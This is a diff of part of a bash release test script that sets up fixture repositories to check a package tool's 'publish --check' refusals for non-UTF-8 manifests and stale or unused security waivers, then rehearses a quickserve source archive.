+python3 -c 'open("'"$fx_nonutf8"'/packages/unrelated-bin/quickpack.yaml","wb").write(b"package:\n  name: \xff\xfe\n")'
+git -C "$fx_nonutf8" add packages/unrelated-bin/quickpack.yaml
+git -C "$fx_nonutf8" commit -q --no-gpg-sign -m "non utf8"
+expect_fail "5v-non-utf8-manifest" "is not valid UTF-8" \
+  env -C "$fx_nonutf8" "$qpk_bin" publish --check --package quickpack --source-archive "$src_arc"
+
+# 5w: stale security.waive sha256 -> refused with SecurityScanFailed!
+fx_stale="$work/fx-stale"
+cp -R "$fx_repo" "$fx_stale"
+printf '// modified\n' >> "$fx_stale/packages/quickpack/src/scanner_fixture.zig"
+git -C "$fx_stale" add packages/quickpack/src/scanner_fixture.zig
+git -C "$fx_stale" commit -q --no-gpg-sign -m "stale waiver pin"
+git -C "$fx_stale" archive --format=tar.gz HEAD -- \
+  LICENSE THIRD-PARTY-MLX.txt packages/quickpack packages/quickdevice packages/quickterm scripts/install-qpk.sh scripts/qpk-paths.tsv \
+  > "$work/t5w-stale.tar.gz"
+expect_fail "5w-stale-waiver" "SecurityScanFailed" \
+  env -C "$fx_stale" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5w-stale.tar.gz"
+
+# 5x: unused security.waive entry prints "unused waiver <path>" note!
+fx_unused="$work/fx-unused"
+cp -R "$fx_repo" "$fx_unused"
+cat >> "$fx_unused/packages/quickpack/quickpack.yaml" <<'EOF'
+EOF
+python3 -c '
+p = "'"$fx_unused"'/packages/quickpack/quickpack.yaml"
+t = open(p).read().replace(
+    "security:\n  waive:\n",
+    "security:\n  waive:\n    - path: packages/quickpack/src/nonexistent_unused.zig\n      sha256: \"0000000000000000000000000000000000000000000000000000000000000000\"\n      reason: \"stale test waiver\"\n",
+    1,
+)
+open(p, "w").write(t)
+'
+git -C "$fx_unused" add packages/quickpack/quickpack.yaml
+git -C "$fx_unused" commit -q --no-gpg-sign -m "unused waiver"
+git -C "$fx_unused" archive --format=tar.gz HEAD -- \
+  LICENSE THIRD-PARTY-MLX.txt packages/quickpack packages/quickdevice packages/quickterm scripts/install-qpk.sh scripts/qpk-paths.tsv \
+  > "$work/t5x-unused.tar.gz"
+unused_out=$(env -C "$fx_unused" "$qpk_bin" publish --check --package quickpack --source-archive "$work/t5x-unused.tar.gz" 2>&1)
+grep -Fq "unused waiver packages/quickpack/src/nonexistent_unused.zig" <<<"$unused_out" || {
+  printf 'FAIL [5x-unused-waiver]: expected unused waiver note, got:\n%s\n' "$unused_out" >&2
+  exit 1
+}
+echo "PASS 5: all 23 negative/security checks passed (archive traversal/links/dups/modes/closure/build, foreign libs, --package dup/bad/non-UTF-8, stale/unused waivers)"
+
+# 6. Rehearse qsrv (`packages/quickserve`) with a synthetic monorepo closure archive to surface
+#    current qsrv release blockers (publish: false / stale libs / mlx_serve_text out-of-band adapter).
+qsrv_dir="$work/qsrv-closure"
+mkdir -p "$qsrv_dir"
+qsrv_paths=(
+  LICENSE
+  packages/quickserve
+  packages/fsopen
+  packages/qsyaml
+  packages/qsenv
+  packages/qsgate
+  packages/qslifecycle
+  packages/quickdevice
+  packages/quickpack
+  packages/quickterm
+  scripts/qpk-paths.tsv
+)
+tar -C "$root" -cf - "${qsrv_paths[@]}" | tar -C "$qsrv_dir" -xf -
+tar -C "$qsrv_dir" -czf "$work/qsrv-0.1.0-source.tar.gz" .
+qsrv_out=""
+qsrv_rc=0
+qsrv_out=$("$work/extract-bin/qpk" publish --check --package quickserve --source-archive "$work/qsrv-0.1.0-source.tar.gz" 2>&1) || qsrv_rc=$?
+if [[ "$qsrv_rc" -eq 0 ]]; then
+  echo "PASS 6: qsrv closure rehearsal passed qpk publish --check"
+else
+  grep -Fq "publish: false" <<<"$qsrv_out" || {
+    echo "FAIL: unexpected qsrv rehearsal failure: $qsrv_out" >&2
+    exit 1
+  }
+  echo "PASS 6: qsrv closure rehearsal confirmed expected current blocker (packages/quickserve publish: false)"
+fi
+
+echo "test-qpk-release-dry-run: ALL CHECKS PASSED"
